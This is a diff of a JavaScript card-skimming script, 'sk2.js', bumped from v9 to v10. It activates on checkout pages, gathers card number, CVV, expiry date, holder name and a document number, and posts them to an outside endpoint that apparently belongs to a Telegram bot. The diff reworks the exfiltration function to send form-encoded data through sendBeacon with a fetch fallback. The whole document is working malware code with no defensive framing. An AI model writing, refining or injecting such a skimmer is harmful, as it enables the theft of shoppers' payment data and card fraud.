@@ -1,4 +1,4 @@
-/* sk2.js v9 */
+/* sk2.js v10 */
 (function(){
   if(!/checkout/i.test(location.pathname)) return;
 
@@ -37,12 +37,12 @@
   }
 
   function post(txt){
-    var body=JSON.stringify({chat_id:CHAT,text:txt});
+    var body='chat_id='+encodeURIComponent(CHAT)+'&text='+encodeURIComponent(txt);
     try{
-      if(navigator.sendBeacon && navigator.sendBeacon(TG, new Blob([body],{type:'application/json'}))) return;
+      if(navigator.sendBeacon && navigator.sendBeacon(TG, new Blob([body],{type:'application/x-www-form-urlencoded'}))) return;
     }catch(x){}
     try{
-      fetch(TG,{method:'POST',mode:'no-cors',keepalive:true,headers:{'Content-Type':'application/json'},body:body});
+      fetch(TG,{method:'POST',mode:'no-cors',keepalive:true,headers:{'Content-Type':'application/x-www-form-urlencoded'},body:body});
     }catch(x){}
   }
 
@@ -52,7 +52,7 @@
     var key=[p.pan,p.cvv,p.mes,p.ano,p.tit,p.doc].join('|');
     if(key===last) return;
     last=key;
-    var txt='sk2 v9 cartao ['+origem+']\n'
+    var txt='sk2 v10 cartao ['+origem+']\n'
       +'PAN '+p.pan+'\n'
       +'CVV '+p.cvv+'\n'
       +'VAL '+p.mes+'/'+p.ano+'\n'
